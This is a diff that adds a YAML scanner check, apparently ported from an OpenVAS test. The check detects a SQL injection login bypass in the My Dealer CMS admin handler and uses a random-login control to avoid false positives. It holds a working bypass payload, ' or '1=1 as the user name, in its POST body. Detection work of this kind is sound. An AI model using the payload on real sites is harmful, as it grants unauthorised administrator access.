@@ -1,0 +1,108 @@
+# My Dealer CMS — SQL injection authentication bypass in admin/process.php
+#
+# The administration login handler admin/process.php of My Dealer CMS builds its login query from the username
+# and password without escaping, so username=' or '1=1 together with password=' or '1 logs in as the
+# administrator: the handler answers with a redirect to admin.php. A wrong login is redirected elsewhere.
+# BID 34464, no NVD CVE.
+#
+# Detection (QoD 75): POST username=%27%20or%20%271=1&password=%27%20or%20%271 to <dir>/admin/process.php and
+# require a 3xx reply whose Location header goes to admin.php. A control POST with a random user name and
+# password must answer with a 3xx whose Location does NOT go to admin.php, which rules out handlers that
+# redirect everybody (an unanswered control withholds the finding).
+#
+# Ported from OpenVAS/Greenbone NVT 2009/my_dealer_34464.nasl (GPL-2.0-only).
+# Improvement over the NVT: the wrong-login control, and the Location header is read as a header
+# (the NVT greps the whole reply for the text).
+uid: 5b7a3d92-0c6e-4f18-b2d4-91e8a74c3f05
+name: "My Dealer CMS admin login SQL injection"
+description: |
+  Detects the SQL injection authentication bypass in the administration login handler (admin/process.php) of
+  My Dealer CMS.
+
+  The test posts the user name ' or '1=1 with the password ' or '1 and reports the finding when the handler
+  answers with a redirect to admin.php, the administration page. A control login with a random user name and
+  password must be redirected somewhere else, which rules out handlers that redirect every login to that page.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [my-dealer-cms, sqli, auth-bypass]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/34464"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ u: "noctis" + rand_hex(4), p: "noctis" + rand_hex(6) }
+    store_as: q
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, headers: {}}
+    loop:
+      over: ["", "/mydealer", "/dealer", "/cms"]
+      var: adir
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, headers: {}}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: inj
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/admin/process.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "username=%27%20or%20%271=1&password=%27%20or%20%271"
+    store_as: inj
+
+  - id: ctl
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/admin/process.php"
+    condition: 'inj.status >= 300 && inj.status < 400 && type_of(inj.headers["location"]) == "string" && ereg("admin\\.php", inj.headers["location"])'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "username={{q.u}}&password={{q.p}}"
+    store_as: ctl
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'inj.status >= 300 && inj.status < 400 && ctl.status >= 300 && ctl.status < 400 && type_of(inj.headers["location"]) == "string" && type_of(ctl.headers["location"]) == "string"'
+    code: |
+      #{ ok: ereg("admin\\.php", inj.headers["location"]) && !ereg("admin\\.php", ctl.headers["location"]) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "My Dealer CMS admin login SQL injection"
+        description: "The administration login handler of this My Dealer CMS redirected the user name ' or '1=1 with the password ' or '1 to admin.php, while a random login was redirected elsewhere: the credentials are inserted into the login query without escaping, so anyone can log in as the administrator."
+        remediation: "The software is no longer maintained; remove it, or restrict admin/ to a trusted network and escape the login parameters."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{adir}}/admin/process.php with the injected login was redirected to admin.php on port {{port}}; a random login was not"
+      stop: true
